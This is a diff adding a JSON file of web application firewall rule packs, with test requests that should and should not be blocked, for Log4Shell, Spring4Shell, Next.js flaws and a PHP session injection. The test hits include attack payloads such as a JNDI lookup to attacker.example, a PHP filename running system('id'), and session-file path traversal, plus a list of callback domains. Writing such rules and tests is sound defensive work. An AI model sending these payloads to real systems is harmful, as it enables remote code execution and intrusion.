@@ -1,0 +1,209 @@
+{
+	"_comment": "SHIELD: Edge WAF rule packs (virtual patches), pushed to enrolled Edge instances with the platform policy (edgeWaf.rulePacks). Rule ids stay in 88000000-88999999; no ctl or exec actions; one directive per string. cli/internal/edge/platform_waf_monorepo_test.go runs the pack tests on every pack (cli/internal/edge/packtest.go: compiled alone with Coraza, each hit matches, no miss does, inspection p99 under 1ms). A pack blocks only on routes whose WAF is in block mode; elsewhere it reports.",
+	"packs": [
+		{
+			"id": "next-middleware-subrequest",
+			"cve": "CVE-2025-29927",
+			"rules": [
+				"SecRule REQUEST_HEADERS:x-middleware-subrequest \"@rx .\" \"id:88000001,phase:1,deny,status:403,log,msg:'CVE-2025-29927 Next.js middleware bypass header',tag:'attack-protocol',tag:'shield360-pack/next-middleware-subrequest'\""
+			],
+			"hits": [{ "path": "/dashboard", "headers": { "X-Middleware-Subrequest": "middleware:middleware:middleware" } }],
+			"misses": [{ "path": "/dashboard", "headers": { "X-Requested-With": "XMLHttpRequest" } }]
+		},
+		{
+			"id": "compressed-request-body",
+			"cve": "",
+			"rules": [
+				"SecRule REQUEST_HEADERS:content-encoding \"@rx (?i)(br|gzip|deflate|zstd|compress)\" \"id:88000101,phase:1,deny,status:415,log,msg:'Compressed request body (decompression bomb or WAF evasion)',tag:'attack-protocol',tag:'shield360-pack/compressed-request-body'\""
+			],
+			"hits": [{ "path": "/api/upload", "method": "POST", "headers": { "Content-Encoding": "br", "Content-Type": "application/json" } }],
+			"misses": [{ "path": "/api/upload", "method": "POST", "headers": { "Content-Type": "application/json" } }]
+		},
+		{
+			"id": "log4shell",
+			"cve": "CVE-2021-44228",
+			"rules": [
+				"SecRule REQUEST_URI|REQUEST_HEADERS|REQUEST_COOKIES|ARGS \"@rx (?i)\\$\\{(?:jndi|lower:|upper:|env:|sys:|date:|::-)\" \"id:88000201,phase:2,deny,status:403,log,t:none,t:urlDecodeUni,msg:'CVE-2021-44228 Log4j JNDI lookup',tag:'attack-rce',tag:'shield360-pack/log4shell'\""
+			],
+			"hits": [
+				{ "path": "/", "headers": { "User-Agent": "${jndi:ldap://attacker.example/a}" } },
+				{ "path": "/search?q=%24%7Bjndi%3Aldap%3A%2F%2Fx%7D" }
+			],
+			"misses": [{ "path": "/search?q=price%20%24%7B10%7D" }]
+		},
+		{
+			"id": "spring4shell",
+			"cve": "CVE-2022-22965",
+			"rules": [
+				"SecRule ARGS_NAMES \"@rx (?i)class\\.module\\.classloader\" \"id:88000301,phase:2,deny,status:403,log,t:none,t:urlDecodeUni,msg:'CVE-2022-22965 Spring class loader binding',tag:'attack-rce',tag:'shield360-pack/spring4shell'\""
+			],
+			"hits": [{ "path": "/greeting?class.module.classLoader.resources.context.parent.pipeline.first.pattern=x" }],
+			"misses": [{ "path": "/greeting?className=report" }]
+		},
+		{
+			"id": "oast-callback",
+			"cve": "",
+			"rules": [
+				"SecRule ARGS|REQUEST_HEADERS|REQUEST_BODY|REQUEST_URI \"@pm .vuleye.pw .ceye.io .exeye.io .oastify.com .eyes.sh .burpcollaborator.net .tu4.org .2xss.cc .bxss.me .godns.vip .dnslog.cn .0kee.360.cn .r87.me .xn--9tr.com .vxtrans.com .vxtrans.link .interact.sh .oast.fun .oast.pro .oast.live .oast.site .oast.online .oast.me .requestbin.net\" \"id:88000401,phase:2,deny,status:403,log,t:none,t:urlDecodeUni,t:lowercase,msg:'Out-of-band callback domain (OAST: interactsh, Burp Collaborator, dnslog)',tag:'attack-oast',tag:'shield360-pack/oast-callback'\""
+			],
+			"hits": [
+				{
+					"path": "/api/fetch?url=http://c59d2bq5uhk1lq4ouqlgxyz.oast.fun/"
+				},
+				{
+					"path": "/api/preview?u=https%3A%2F%2Fx7.oastify.com%2Fa"
+				},
+				{
+					"path": "/",
+					"headers": {
+						"Referer": "http://abc123.interact.sh/"
+					}
+				},
+				{
+					"path": "/",
+					"headers": {
+						"X-Forwarded-Host": "q1.burpcollaborator.net"
+					}
+				},
+				{
+					"path": "/search?q=${jndi:ldap://k3.dnslog.cn/a}"
+				},
+				{
+					"path": "/api/import",
+					"method": "POST",
+					"headers": {
+						"Content-Type": "application/json"
+					},
+					"body": "{\"webhook\":\"http://z9.oast.pro/cb\"}"
+				},
+				{
+					"path": "/login",
+					"method": "POST",
+					"headers": {
+						"Content-Type": "application/x-www-form-urlencoded"
+					},
+					"body": "user=a&next=http%3A%2F%2Fp.ceye.io"
+				}
+			],
+			"misses": [
+				{
+					"path": "/api/fetch?url=https://example.com/image.png"
+				},
+				{
+					"path": "/hooks",
+					"method": "POST",
+					"headers": {
+						"Content-Type": "application/json"
+					},
+					"body": "{\"url\":\"https://webhook.site/1b2c\",\"tunnel\":\"https://a1.ngrok.io/x\"}"
+				},
+				{
+					"path": "/",
+					"headers": {
+						"Referer": "https://www.google.com/"
+					}
+				},
+				{
+					"path": "/blog/what-is-oast-testing"
+				},
+				{
+					"path": "/search?q=toast.fun+recipes"
+				},
+				{
+					"path": "/api/dns?host=10.0.0.1.nip.io"
+				}
+			]
+		},
+		{
+			"id": "next-image-svg",
+			"cve": "GHSA-2464-fhr4-w9xw",
+			"rules": [
+				"SecRule REQUEST_URI \"@rx (?i)^/_next/image\\?(?:[^#]*&)?url=(?:[^&#]*\\.svgz?(?:[?#&]|$)|data:image/svg)\" \"id:88000501,phase:1,deny,status:403,log,t:none,t:urlDecodeUni,msg:'GHSA-2464-fhr4-w9xw Next.js image optimizer SVG',tag:'attack-rce',tag:'shield360-pack/next-image-svg'\""
+			],
+			"hits": [
+				{
+					"path": "/_next/image?url=%2Fuploads%2Fevil.svg&w=640&q=75"
+				},
+				{
+					"path": "/_next/image?w=64&q=75&url=https%3A%2F%2Fevil.example%2Fx.svg"
+				},
+				{
+					"path": "/_next/image?url=%2Fa.SVG%3Fv%3D2&w=32&q=75"
+				},
+				{
+					"path": "/_next/image?url=data%3Aimage%2Fsvg%2Bxml%3Bbase64%2CPHN2Zz4%3D&w=32&q=75"
+				}
+			],
+			"misses": [
+				{
+					"path": "/_next/image?url=%2Flogo.png&w=640&q=75"
+				},
+				{
+					"path": "/_next/image?url=%2Fsvgs%2Flogo.png&w=640&q=75"
+				},
+				{
+					"path": "/icons/logo.svg"
+				},
+				{
+					"path": "/_next/static/media/logo.svg"
+				}
+			]
+		},
+		{
+			"id": "php-session-upload-progress",
+			"cve": "CVE-2026-109618",
+			"rules": [
+				"SecRule FILES \"@rx (?:<\\?(?:php|=)?|\\|[OCa]:[0-9]+:)\" \"id:88000601,phase:2,deny,status:403,log,t:none,msg:'CVE-2026-109618 PHP session upload progress code injection in an upload file name',tag:'attack-injection-php',tag:'shield360-pack/php-session-upload-progress'\"",
+				"SecRule ARGS|REQUEST_FILENAME \"@rx (?i)(?:\\.\\.[/\\\\]|/tmp/|/var/lib/php|/sessions?/)(?:[^&]*[/\\\\])?sess_[a-z0-9,-]{4,}\" \"id:88000602,phase:2,deny,status:403,log,t:none,t:urlDecodeUni,msg:'CVE-2026-109619 PHP session file inclusion',tag:'attack-lfi',tag:'shield360-pack/php-session-upload-progress'\""
+			],
+			"hits": [
+				{
+					"path": "/index.php",
+					"method": "POST",
+					"headers": {
+						"Content-Type": "multipart/form-data; boundary=B"
+					},
+					"body": "--B\r\nContent-Disposition: form-data; name=\"PHP_SESSION_UPLOAD_PROGRESS\"\r\n\r\nx\r\n--B\r\nContent-Disposition: form-data; name=\"f\"; filename=\"<?php system('id');?>\"\r\n\r\nZ\r\n--B--\r\n"
+				},
+				{
+					"path": "/index.php",
+					"method": "POST",
+					"headers": {
+						"Content-Type": "multipart/form-data; boundary=B"
+					},
+					"body": "--B\r\nContent-Disposition: form-data; name=\"PHP_SESSION_UPLOAD_PROGRESS\"\r\n\r\nx\r\n--B\r\nContent-Disposition: form-data; name=\"f\"; filename=\"x|O:8:\\\"stdClass\\\":0:{}\"\r\n\r\nZ\r\n--B--\r\n"
+				},
+				{
+					"path": "/index.php?page=../../../../tmp/sessions/sess_verifysession00b"
+				},
+				{
+					"path": "/view.php?file=%2Fvar%2Flib%2Fphp%2Fsessions%2Fsess_abc123def"
+				}
+			],
+			"misses": [
+				{
+					"path": "/index.php",
+					"method": "POST",
+					"headers": {
+						"Content-Type": "multipart/form-data; boundary=B"
+					},
+					"body": "--B\r\nContent-Disposition: form-data; name=\"PHP_SESSION_UPLOAD_PROGRESS\"\r\n\r\nx\r\n--B\r\nContent-Disposition: form-data; name=\"f\"; filename=\"report.pdf\"\r\n\r\nZ\r\n--B--\r\n"
+				},
+				{
+					"path": "/upload",
+					"method": "POST",
+					"headers": {
+						"Content-Type": "multipart/form-data; boundary=B"
+					},
+					"body": "--B\r\nContent-Disposition: form-data; name=\"f\"; filename=\"notes.txt\"\r\n\r\nZ\r\n--B--\r\n"
+				},
+				{
+					"path": "/index.php?page=sessions&sort=asc"
+				},
+				{
+					"path": "/docs/session-management"
+				}
+			]
+		}
+	]
+}
